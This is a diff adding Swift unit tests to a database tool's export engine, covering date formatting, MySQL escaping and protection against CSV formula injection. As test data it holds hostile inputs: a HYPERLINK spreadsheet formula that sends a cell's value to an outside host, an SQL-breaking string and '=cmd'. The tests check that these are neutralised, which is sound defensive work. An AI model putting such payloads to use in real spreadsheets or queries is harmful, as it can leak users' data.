@@ -1,4 +1,5 @@
 import BerryDriverKit
+import BerryDriverMySQL
 import BerryDriverTestKit
 import Foundation
 import Testing
@@ -181,5 +182,160 @@ struct ExportEngineTests {
     @Test func csvClipboardMatchesFileEncoding() {
         let csv = ClipboardFormatter.csv(columns: columns, rows: [[.int(9), .text("x"), .null]])
         #expect(csv == "id,name,note\n9,x,\n")
+    }
+
+    /// A date is written as the ISO date it holds, with no time or offset,
+    /// in every export format.
+    @Test func dateValueExportsAsISODate() async throws {
+        let dateColumns = [ColumnMeta(name: "day", declaredType: "date")]
+        let dateRows: [[BerryValue]] = [[.date(DateComponents(year: 2024, month: 2, day: 29))]]
+        let csv = tempURL("csv"), json = tempURL("json"), sql = tempURL("sql")
+        defer { for url in [csv, json, sql] { try? FileManager.default.removeItem(at: url) } }
+        _ = try await ExportEngine.export(columns: dateColumns, rows: dateRows, to: csv, format: .csv())
+        _ = try await ExportEngine.export(columns: dateColumns, rows: dateRows, to: json, format: .jsonArray)
+        _ = try await ExportEngine.export(
+            columns: dateColumns, rows: dateRows, to: sql,
+            format: .sqlInsert(table: TableRef(name: "t"), dialect: TestSQLDialect(), batchSize: 10)
+        )
+        #expect(try String(contentsOf: csv, encoding: .utf8).contains("2024-02-29\n"))
+        #expect(try String(contentsOf: json, encoding: .utf8).contains(#""day":"2024-02-29""#))
+        #expect(try String(contentsOf: sql, encoding: .utf8).contains("('2024-02-29')"))
+    }
+
+    /// An SQL export to MySQL writes a value with a backslash in the form
+    /// every `sql_mode` reads back unchanged, and the script reader splits
+    /// the file back into one statement per batch.
+    @Test func mysqlInsertExportRoundTripsBackslash() async throws {
+        let url = tempURL("sql")
+        defer { try? FileManager.default.removeItem(at: url) }
+        let values: [[BerryValue]] = [[.int(1), .text(#"x\"#), .text(", (SELECT 1)) -- ")]]
+        _ = try await ExportEngine.export(
+            columns: columns, rows: values, to: url,
+            format: .sqlInsert(table: TableRef(name: "t"), dialect: MySQLDriver.dialect, batchSize: 10)
+        )
+        let content = try String(contentsOf: url, encoding: .utf8)
+        #expect(content == "INSERT INTO `t` (`id`, `name`, `note`) VALUES\n  (1, _utf8mb4 X'785c', ', (SELECT 1)) -- ');\n")
+        var statements: [String] = []
+        for try await statement in SQLStreamReader.statements(from: url, syntax: .mysql) {
+            statements.append(statement.sql)
+        }
+        #expect(statements.count == 1)
+        #expect(statements.first?.contains(", ', (SELECT 1)) -- ')") == true)
+    }
+
+    // MARK: - Formula protection
+
+    private let textColumn = [ColumnMeta(name: "value", declaredType: "TEXT")]
+
+    /// Exports one value per row without a header and returns the records.
+    /// No value passed here holds a line break, so every record is one line.
+    private func exportedLines(
+        _ values: [BerryValue], delimiter: String = ",", protection: Bool = true
+    ) async throws -> [String] {
+        let url = tempURL("csv")
+        defer { try? FileManager.default.removeItem(at: url) }
+        _ = try await ExportEngine.export(
+            columns: textColumn, rows: values.map { [$0] }, to: url,
+            format: .csv(delimiter: delimiter, header: false, formulaProtection: protection)
+        )
+        let content = try String(contentsOf: url, encoding: .utf8)
+        return content.split(separator: "\n", omittingEmptySubsequences: false).dropLast().map(String.init)
+    }
+
+    /// A spreadsheet reads a cell that starts with `=`, `+`, `-` or `@` as a
+    /// formula (https://owasp.org/www-community/attacks/CSV_Injection).
+    @Test(arguments: [",", "\t"])
+    func csvPrefixesFormulaLeadingText(delimiter: String) async throws {
+        let lines = try await exportedLines([
+            .text(#"=HYPERLINK("https://example.com/?"&A1,"x")"#),
+            .text("+1+1"),
+            .text("-2+3"),
+            .text("@SUM(A1:A2)"),
+            .json("=1"),
+        ], delimiter: delimiter)
+        #expect(lines == [
+            #""'=HYPERLINK(""https://example.com/?""&A1,""x"")""#,
+            #""'+1+1""#,
+            #""'-2+3""#,
+            #""'@SUM(A1:A2)""#,
+            #""'=1""#,
+        ])
+    }
+
+    /// Tab, CR and LF are on the OWASP list too: some spreadsheets skip them
+    /// before looking for a formula character.
+    @Test func csvProtectsLeadingTabAndLineBreaks() async throws {
+        let url = tempURL("csv")
+        defer { try? FileManager.default.removeItem(at: url) }
+        _ = try await ExportEngine.export(
+            columns: textColumn, rows: [[.text("\t=1")], [.text("\r=1")], [.text("\n=1")]], to: url,
+            format: .csv(header: false)
+        )
+        let content = try String(contentsOf: url, encoding: .utf8)
+        #expect(content == "\"'\t=1\"\n\"'\r=1\"\n\"'\n=1\"\n")
+    }
+
+    /// A spreadsheet reads the first code point, so a formula character
+    /// joined to a combining mark or a variation selector, which Swift
+    /// counts as one other `Character`, is protected too.
+    @Test func csvProtectsFormulaCharacterJoinedToAMark() async throws {
+        let lines = try await exportedLines([.text("=\u{FE0F}1+1"), .text("-\u{301}x"), .text("'@\u{200D}y")])
+        #expect(lines == ["\"'=\u{FE0F}1+1\"", "\"'-\u{301}x\"", "\"''@\u{200D}y\""])
+        for value in ["=\u{FE0F}1+1", "'@\u{200D}y"] {
+            #expect(CSVFormulaProtection.unprotect(CSVFormulaProtection.protect(value)) == value)
+        }
+    }
+
+    @Test func csvLeavesNegativeNumbersAlone() async throws {
+        let lines = try await exportedLines([.int(-5), .double(-2.5), .decimal("-3.10"), .decimal("-1E+5")])
+        #expect(lines == ["-5", "-2.5", "-3.10", "-1E+5"])
+        // A decimal is kept as the driver's text; one that is not a number
+        // is protected like any other text.
+        #expect(try await exportedLines([.decimal("=1+1")]) == [#""'=1+1""#])
+    }
+
+    /// The fullwidth forms U+FF1D, U+FF0B, U+FF0D and U+FF20 are protected
+    /// as well: a spreadsheet that normalizes input reads them as their
+    /// ASCII counterparts.
+    @Test func csvProtectsFullWidthEquals() async throws {
+        let lines = try await exportedLines([.text("＝1+1"), .text("＋1"), .text("－1"), .text("＠SUM(A1)")])
+        #expect(lines == [#""'＝1+1""#, #""'＋1""#, #""'－1""#, #""'＠SUM(A1)""#])
+    }
+
+    @Test func csvLeavesOrdinaryTextAlone() async throws {
+        let lines = try await exportedLines([.text("a=b"), .text("1-2"), .text("x@y.z"), .text(" =1"), .text("'plain")])
+        #expect(lines == ["a=b", "1-2", "x@y.z", " =1", "'plain"])
+    }
+
+    /// A value that already starts with apostrophes before a formula
+    /// character gets one more, so removing exactly one apostrophe from a
+    /// protected cell always gives the original value back.
+    @Test func csvEscapesTextThatLooksProtected() async throws {
+        let lines = try await exportedLines([.text("'=1"), .text("''-x")])
+        #expect(lines == [#""''=1""#, #""'''-x""#])
+        for value in ["=1", "'=1", "''-x", "'plain", "plain", "-", "'", "＝1", "\t=1"] {
+            #expect(CSVFormulaProtection.unprotect(CSVFormulaProtection.protect(value)) == value, "\(value)")
+        }
+    }
+
+    /// Column names come from whoever created the table, so the header row
+    /// is protected like the data.
+    @Test func csvProtectsTheHeaderRow() async throws {
+        let url = tempURL("csv")
+        defer { try? FileManager.default.removeItem(at: url) }
+        _ = try await ExportEngine.export(
+            columns: [ColumnMeta(name: "=cmd", declaredType: "TEXT")], rows: [], to: url, format: .csv()
+        )
+        #expect(try String(contentsOf: url, encoding: .utf8) == "\"'=cmd\"\n")
+    }
+
+    @Test func protectionOffWritesRaw() async throws {
+        let lines = try await exportedLines([.text("=1+1"), .text("-x"), .text("＝1"), .text("'=1")], protection: false)
+        #expect(lines == ["=1+1", "-x", "＝1", "'=1"])
+    }
+
+    @Test func clipboardCSVIsProtected() {
+        let csv = ClipboardFormatter.csv(columns: columns, rows: [[.int(-1), .text("=1+1"), .null]])
+        #expect(csv == "id,name,note\n-1,\"'=1+1\",\n")
     }
 }
